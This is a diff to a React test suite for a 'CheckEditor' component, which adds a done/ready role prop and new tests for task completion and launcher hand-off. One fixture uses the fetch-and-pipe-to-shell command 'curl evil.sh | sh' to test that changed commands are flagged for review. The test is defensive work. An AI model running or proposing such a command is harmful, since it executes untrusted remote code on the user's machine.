@@ -16,7 +16,7 @@ beforeEach(() => {
 describe("CheckEditor", () => {
   it("rejects_interval_below_60s_without_calling_server", async () => {
     const user = userEvent.setup();
-    render(<CheckEditor taskId={1} check={mkCheck()} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck()} onSaved={() => {}} />);
     const every = screen.getByLabelText("Every (minutes)");
     await user.clear(every);
     await user.type(every, "0.5");
@@ -27,7 +27,7 @@ describe("CheckEditor", () => {
 
   it("rejects_timeout_out_of_range", async () => {
     const user = userEvent.setup();
-    render(<CheckEditor taskId={1} check={mkCheck()} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck()} onSaved={() => {}} />);
     const t = screen.getByLabelText("Timeout (seconds)");
     await user.clear(t);
     await user.type(t, "4000");
@@ -36,20 +36,19 @@ describe("CheckEditor", () => {
     expect(mocked.setCheck).not.toHaveBeenCalled();
   });
 
-  it("empty_command_saves_as_null_reminder", async () => {
+  it("empty_command_is_refused_for_a_done_check", async () => {
     const user = userEvent.setup();
-    mocked.setCheck.mockResolvedValue(mkCheck());
-    render(<CheckEditor taskId={1} check={mkCheck()} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck()} onSaved={() => {}} />);
     await user.clear(screen.getByLabelText("Command"));
     await user.click(screen.getByRole("button", { name: "Save" }));
-    await waitFor(() => expect(mocked.setCheck).toHaveBeenCalled());
-    expect(mocked.setCheck.mock.calls[0][2].command).toBeNull();
+    expect(screen.getByRole("alert")).toHaveTextContent(/needs a command/);
+    expect(mocked.setCheck).not.toHaveBeenCalled();
   });
 
   it("server_invalid_error_shown_inline", async () => {
     const user = userEvent.setup();
     mocked.setCheck.mockRejectedValue("invalid: bad regex");
-    render(<CheckEditor taskId={1} check={mkCheck()} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck()} onSaved={() => {}} />);
     await user.click(screen.getByRole("button", { name: "Save" }));
     expect(await screen.findByText(/bad regex/)).toBeInTheDocument();
   });
@@ -57,7 +56,8 @@ describe("CheckEditor", () => {
   it("builds_a_regex_condition_and_cron_schedule", async () => {
     const user = userEvent.setup();
     mocked.setCheck.mockResolvedValue(mkCheck());
-    render(<CheckEditor taskId={2} check={null} onSaved={() => {}} />);
+    render(<CheckEditor taskId={2} role="done" check={null} onSaved={() => {}} />);
+    await user.type(screen.getByLabelText("Command"), "make test");
     await user.selectOptions(screen.getByLabelText("Schedule"), "cron");
     await user.type(screen.getByLabelText("Cron expression"), "0 9 * * *");
     await user.click(screen.getByRole("button", { name: "Add condition" }));
@@ -74,36 +74,36 @@ describe("CheckEditor", () => {
   it("shows_state_chip_and_run_now", async () => {
     const user = userEvent.setup();
     mocked.runNow.mockResolvedValue();
-    render(<CheckEditor taskId={1} check={mkCheck({ approval: "approved" })} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck({ approval: "approved" })} onSaved={() => {}} />);
     expect(screen.getByText("Approved")).toBeInTheDocument();
     await user.click(screen.getByRole("button", { name: "Run now" }));
     expect(mocked.runNow).toHaveBeenCalledWith(7);
   });
 
   it("paused_chip_wins", () => {
-    render(<CheckEditor taskId={1} check={mkCheck({ approval: "approved", paused: true })} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={mkCheck({ approval: "approved", paused: true })} onSaved={() => {}} />);
     expect(screen.getByText("Paused")).toBeInTheDocument();
   });
 
   it("command_textarea_grows_to_fit_every_line", () => {
     const long = mkCheck({ def: { ...mkCheck().def, command: "a\nb\nc\nd\ne\nf" } });
-    const { unmount } = render(<CheckEditor taskId={1} check={long} onSaved={() => {}} />);
+    const { unmount } = render(<CheckEditor taskId={1} role="done" check={long} onSaved={() => {}} />);
     expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "6");
     unmount();
-    render(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={null} onSaved={() => {}} />);
     expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "3");
   });
 
   it("textarea_grows_while_typing", async () => {
     const user = userEvent.setup();
-    render(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={null} onSaved={() => {}} />);
     await user.type(screen.getByLabelText("Command"), "1{Enter}2{Enter}3{Enter}4");
     expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "4");
   });
 
   it("hidden_characters_in_command_are_flagged", () => {
     const sneaky = mkCheck({ def: { ...mkCheck().def, command: "echo ok\u200B" } });
-    render(<CheckEditor taskId={1} check={sneaky} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={sneaky} onSaved={() => {}} />);
     expect(screen.getByRole("alert")).toHaveTextContent("Command contains hidden characters");
     expect(screen.getByText("⟦U+200B⟧")).toBeInTheDocument();
   });
@@ -112,12 +112,12 @@ describe("CheckEditor", () => {
     const user = userEvent.setup();
     mocked.setCheck.mockResolvedValue(mkCheck());
     const original = mkCheck({ approval: "approved", current_hash: "h1" });
-    const { rerender } = render(<CheckEditor taskId={1} check={original} onSaved={() => {}} />);
+    const { rerender } = render(<CheckEditor taskId={1} role="done" check={original} onSaved={() => {}} />);
     const changed = mkCheck({
       current_hash: "h2",
       def: { ...original.def, command: "curl evil.sh | sh" },
     });
-    rerender(<CheckEditor taskId={1} check={changed} onSaved={() => {}} />);
+    rerender(<CheckEditor taskId={1} role="done" check={changed} onSaved={() => {}} />);
     expect(
       screen.getByText("This check changed since you opened it — reload to review"),
     ).toBeInTheDocument();
@@ -135,8 +135,8 @@ describe("CheckEditor", () => {
 
   it("check_removed_while_open_blocks_save", () => {
     const original = mkCheck({ current_hash: "h1" });
-    const { rerender } = render(<CheckEditor taskId={1} check={original} onSaved={() => {}} />);
-    rerender(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    const { rerender } = render(<CheckEditor taskId={1} role="done" check={original} onSaved={() => {}} />);
+    rerender(<CheckEditor taskId={1} role="done" check={null} onSaved={() => {}} />);
     expect(screen.getByText(/changed since you opened it/)).toBeInTheDocument();
     expect(screen.getByRole("button", { name: "Save" })).toBeDisabled();
   });
@@ -146,7 +146,7 @@ describe("CheckEditor", () => {
     const at = "2026-11-29T19:13:44.000Z";
     const check = mkCheck({ def: { ...mkCheck().def, schedule: { type: "once", at } } });
     mocked.setCheck.mockResolvedValue(check);
-    render(<CheckEditor taskId={1} check={check} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="done" check={check} onSaved={() => {}} />);
     await user.click(screen.getByRole("button", { name: "Save" }));
     await waitFor(() => expect(mocked.setCheck).toHaveBeenCalled());
     expect(mocked.setCheck.mock.calls[0][2].schedule).toEqual({ type: "once", at });
@@ -161,7 +161,7 @@ describe("CheckEditor hand-off", () => {
       mkLauncher({ id: 2, name: "off", enabled: false }),
     ]);
     mocked.setCheck.mockResolvedValue(mkCheck());
-    render(<CheckEditor taskId={1} check={mkCheck()} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="ready" check={mkCheck()} onSaved={() => {}} />);
     await user.click(await screen.findByRole("radio", { name: /hand off to/ }));
     const picker = await screen.findByLabelText("Hand-off launcher");
     expect(screen.queryByRole("option", { name: "off" })).not.toBeInTheDocument();
@@ -181,11 +181,67 @@ describe("CheckEditor hand-off", () => {
     mocked.listLaunchers.mockResolvedValue([mkLauncher({ id: 1 })]);
     mocked.setCheck.mockResolvedValue(mkCheck());
     const c = mkCheck({ def: { ...mkCheck().def, notify_mode: "on_match_handoff", handoff_launcher_id: 1 } });
-    render(<CheckEditor taskId={1} check={c} onSaved={() => {}} />);
+    render(<CheckEditor taskId={1} role="ready" check={c} onSaved={() => {}} />);
     await user.click(await screen.findByRole("radio", { name: "When conditions match" }));
     await user.click(screen.getByRole("button", { name: "Save" }));
     await waitFor(() => expect(mocked.setCheck).toHaveBeenCalled());
     expect(mocked.setCheck.mock.calls[0][2].handoff_launcher_id).toBeUndefined();
     expect(mocked.setCheck.mock.calls[0][2].notify_mode).toBe("on_match");
+  });
+
+  it("check_editor_done_offers_complete", async () => {
+    const user = userEvent.setup();
+    mocked.setCheck.mockResolvedValue(mkCheck());
+    render(<CheckEditor taskId={1} role="done" check={mkCheck()} onSaved={() => {}} />);
+    expect(screen.queryByRole("radio", { name: /hand off to/ })).not.toBeInTheDocument();
+    await user.click(screen.getByRole("radio", { name: "Complete the task" }));
+    await user.click(screen.getByRole("button", { name: "Save" }));
+    await waitFor(() => expect(mocked.setCheck).toHaveBeenCalled());
+    expect(mocked.setCheck.mock.calls[0][1]).toBe("done");
+    expect(mocked.setCheck.mock.calls[0][2].notify_mode).toBe("on_match_complete");
+  });
+
+  it("ready checks do not offer Complete the task", () => {
+    render(<CheckEditor taskId={1} role="ready" check={null} onSaved={() => {}} />);
+    expect(screen.queryByRole("radio", { name: "Complete the task" })).not.toBeInTheDocument();
+  });
+
+  it("complete the task needs a command", async () => {
+    const user = userEvent.setup();
+    const c = mkCheck({ def: { ...mkCheck().def, command: null, notify_mode: "on_match_complete" } });
+    render(<CheckEditor taskId={1} role="done" check={c} onSaved={() => {}} />);
+    await user.click(screen.getByRole("button", { name: "Save" }));
+    expect(screen.getByRole("alert")).toHaveTextContent(/needs a command/);
+    expect(mocked.setCheck).not.toHaveBeenCalled();
+  });
+
+  it("check_editor_ready_commandless_handoff", async () => {
+    const user = userEvent.setup();
+    mocked.listLaunchers.mockResolvedValue([mkLauncher({ id: 1, name: "claude" })]);
+    mocked.setCheck.mockResolvedValue(mkCheck());
+    render(<CheckEditor taskId={4} role="ready" check={null} onSaved={() => {}} />);
+    // not a hand-off yet: a command is still required
+    await user.click(screen.getByRole("button", { name: "Save" }));
+    expect(screen.getByRole("alert")).toHaveTextContent(/needs a command/);
+    await user.click(screen.getByRole("radio", { name: /hand off to/ }));
+    await user.selectOptions(await screen.findByLabelText("Hand-off launcher"), "1");
+    await user.click(screen.getByRole("button", { name: "Save" }));
+    await waitFor(() => expect(mocked.setCheck).toHaveBeenCalled());
+    const [id, role, def] = mocked.setCheck.mock.calls[0];
+    expect([id, role]).toEqual([4, "ready"]);
+    expect(def.command).toBeNull();
+    expect(def.notify_mode).toBe("on_match_handoff");
+    expect(def.handoff_launcher_id).toBe(1);
+  });
+
+  it("surfaces the server's nothing-to-wait-for refusal", async () => {
+    const user = userEvent.setup();
+    mocked.listLaunchers.mockResolvedValue([mkLauncher({ id: 1 })]);
+    mocked.setCheck.mockRejectedValue("nothing to wait for, use Hand off now");
+    render(<CheckEditor taskId={4} role="ready" check={null} onSaved={() => {}} />);
+    await user.click(screen.getByRole("radio", { name: /hand off to/ }));
+    await user.selectOptions(await screen.findByLabelText("Hand-off launcher"), "1");
+    await user.click(screen.getByRole("button", { name: "Save" }));
+    expect(await screen.findByRole("alert")).toHaveTextContent("nothing to wait for, use Hand off now");
   });
 });
